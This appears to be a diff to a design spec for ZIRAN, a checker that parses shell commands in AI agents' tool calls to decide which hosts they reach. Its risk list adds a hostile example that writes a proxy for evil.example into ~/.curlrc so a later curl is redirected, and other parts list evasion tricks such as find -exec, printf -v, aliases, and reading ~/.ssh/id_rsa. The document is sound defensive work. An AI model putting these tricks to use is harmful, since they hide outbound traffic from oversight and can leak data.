@@ -18,17 +18,20 @@ Under a scope no wrapped tool runs. So the harm is a wrong record: a send to the
 - A shell reads a line in another way than ZIRAN, and an outside name hides in the difference. A generated test compares the words with those of bash.
 - An option takes a value that ZIRAN reads as an address, or the other way round. An option that is in no table is refused.
 - A program that looks local runs another one, as `find -exec`, `printf -v` or `sed` can.
+- One part of a line changes what a later one does: `echo 'proxy = evil.example' > ~/.curlrc; curl http://127.0.0.1/`.
 - So many ordinary commands are refused that a scan under a scope proves nothing.
 
 ## Rules
 
-- FR-001: A command is one program with its words. Quotes, `\` before a line break, a plain file behind `>`, `>>`, `&>` or `<`, and `2>&1` are understood. A pipe, a list, a second line, a comment, a here-document, a substitution, a setting before the command and any other special character are not.
+- FR-001: A command is one program with its words. Quotes, `\` before a line break, a plain file behind `>`, `>>`, `&>` or `<`, and `2>&1` are understood. `&`, `|&`, a group, a comment, a here-document, a substitution, a setting before the command and any other special character are not.
+- FR-001a: A line is split at `|`, `&&`, `||`, `;` and a line break outside quotes. Each part must be understood alone, and each address of each part must be inside. One part that is not understood refuses the whole command.
+- FR-001b: A part may write a file. When the file could be read by a program that does not name it (a dot file, a path outside a short list of folders, `curlrc`, `wgetrc`, `hosts`, or the name of a program), it must be written by the last part, with no other part that sends. This holds for `>`, `tee`, `cp`, `mv`, `dd`, `ln`, `gzip`, `uniq`, `xxd`, and for the output options and file names of `curl` and `wget`. After `cd` to such a folder it holds for every file.
 - FR-002: `curl` and `wget` are read by their options. An option in no table makes the command not understood. Options that change where the request goes, or that read options or URLs from a file, are never in a table.
 - FR-003: Each address of `curl` or `wget` goes through the reader of spec 216, so one rule says what is inside. `file:///path` names no host. Without an address the command is not understood.
-- FR-004: A program that opens no connection and starts no other program is answered with any arguments, `$NAME` and patterns included. `find` needs its options in a table. A command that sends may hold no variable and no pattern.
-- FR-005: `bash`, `sh` or `zsh` with `-c` or `-lc` and one command is read as that command.
+- FR-004: A program that opens no connection and starts no other program is answered with any arguments, `$NAME` and patterns included. `printf` takes `%s` alone, since `-v` and numbers can run a command. `find` needs its options in a table. A command that sends may hold no variable and no pattern.
+- FR-005: `bash`, `sh` or `zsh` with `-c` or `-lc` and one text is read as that line.
 - FR-006: A command that is not understood is recorded as `(command not understood)`.
-- FR-007: A command stands in an argument whose name ends in `command`, `cmd`, `shell`, `bash` or `script`, or a plural of these. For a tool whose name says it is a shell and that has no such argument, `input`, `arg1` and `code` count too. A list is the words of one command, or several commands when the name is a plural or the first entry holds white space. `args` and its like beside a command belong to it.
+- FR-007: A command stands in an argument whose name ends in `command`, `cmd`, `shell`, `bash` or `script`, or a plural of these. For a tool whose name says it is a shell and that has no such argument, `input`, `arg1` and `code` count too. A list is the words of one command, or several lines that run one after the other when the name is a plural or the first entry holds white space. `args` and its like beside a command belong to it.
 - FR-008: URLs and mail addresses in a command are read as before too, so nothing that was refused is answered.
 - FR-009: The time grows with the length of the command, no faster.
 
@@ -39,7 +42,8 @@ A table of commands for each side, with the cases of the four earlier reviews. E
 ## Assumptions
 
 - Commands that send nothing: before, a call with `ls` or `cat notes.md` was answered, and `cat ~/.ssh/id_rsa` got canary data. That stays for the programs of FR-004, since they cannot send whatever their arguments are. Every other program is refused, also `git status`: ZIRAN cannot tell what it does. A list of programs that turned out too short would overturn this.
-- One command only, as the item asks. Coding agents mostly write several in one call, and those are all refused. If scans under a scope lose too many proofs, each part of a list can be read alone.
+- A file that `curl` or a local program is told to read, as in `cat a > b.txt; curl -d @b.txt`, changes the data and not the host.
+- Literal arithmetic, `echo x$((6*7))`, stays refused with the other expansions. Eight commands of the attack vectors use it to prove that a shell ran, which a stubbed shell never does.
 - `script` holds a shell command. A browser tool that takes JavaScript there is refused. Such a tool in common use would overturn this.
 - `view`, `create`, `str_replace`, `insert` and `undo_edit` alone are the commands of a text editor tool and name no host.
 - `ssh` and `scp` are not in the table: `~/.ssh/config` can give a name another host. `nc` has versions with different options.
@@ -47,4 +51,4 @@ A table of commands for each side, with the cases of the four earlier reviews. E
 
 ## Limits
 
-A config file (`~/.curlrc`), an alias or a proxy set earlier in the same shell, standard input given in another argument, and a redirect by the sink are not seen. The exploitation page lists them.
+A config file (`~/.curlrc`) from before the call, an alias or a proxy set earlier in the same shell, standard input given in another argument, and a redirect by the sink are not seen. The exploitation page lists them.
